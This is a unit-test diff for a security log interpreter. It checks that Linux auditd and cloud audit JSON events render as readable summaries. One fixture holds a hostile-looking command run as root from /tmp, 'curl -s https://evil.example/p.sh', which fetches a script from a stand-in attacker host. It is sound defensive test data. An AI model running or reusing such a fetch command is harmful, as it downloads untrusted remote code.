@@ -144,6 +144,35 @@ class StoreTest(unittest.TestCase):
         self.assertIn("svc_backup", interp_sum)
         self.assertIn("runas.exe", interp_sum)
         self.assertEqual(interp_fields.get("event_id"), "4648")
+        # Release 18.13 (issue #1): Linux auditd JSON & Cloud API cloud audit JSON render as human-readable summaries (never raw JSON)
+        audit_json = json.dumps({
+            "ID": "1700000200.001:10002",
+            "SYSCALL": {"arch": "0xc000003e", "syscall": 59, "success": "yes", "exit": 0, "ppid": 336171,
+                        "pid": 336172, "auid": 25865, "uid": 0, "exe": "/usr/bin/bash", "comm": "bash"},
+            "EXECVE": {"argc": 3, "a0": "/bin/bash", "a1": "-c", "a2": "curl -s https://evil.example/p.sh"},
+            "CWD": {"cwd": "/tmp"},
+        })
+        aud_sum, aud_f = workspace._interpret_event(audit_json, "srv-01", "Shell command")
+        self.assertIn("Process executed (execve)", aud_sum)
+        self.assertIn("curl -s https://evil.example/p.sh", aud_sum)
+        self.assertNotIn('{"ID"', aud_sum)
+        self.assertEqual(aud_f.get("syscall"), "execve")
+        self.assertEqual(aud_f.get("auid"), "25865")
+        self.assertEqual(aud_f.get("cwd"), "/tmp")
+        ct_json = json.dumps({
+            "eventName": "CreateAccessKey", "eventSource": "iam.cloud.example",
+            "userIdentity": {"userName": "deploy-bot"}, "sourceIPAddress": "203.0.113.9", "cloudRegion": "eu-west-1",
+        })
+        ct_sum, ct_f = workspace._interpret_event(ct_json, "cloud")
+        self.assertIn("Cloud API CreateAccessKey (iam)", ct_sum)
+        self.assertIn("deploy-bot", ct_sum)
+        self.assertNotIn("{", ct_sum)
+        self.assertEqual(ct_f.get("src_ip"), "203.0.113.9")
+        # Structured executive answers carry scannable headline/metrics/bullets fields
+        start_ans = next(a for a in self.snap["answers"] if a["key"] == "how_it_started")
+        self.assertTrue(start_ans.get("headline"))
+        self.assertIsInstance(start_ans.get("metrics"), list)
+        self.assertIsInstance(start_ans.get("bullets"), list)
         # Snapshot episode events carry interpreted summary & fields alongside raw text
         ev_eps = [e for e in self.snap["episodes"] if e.get("events")]
         self.assertTrue(ev_eps)
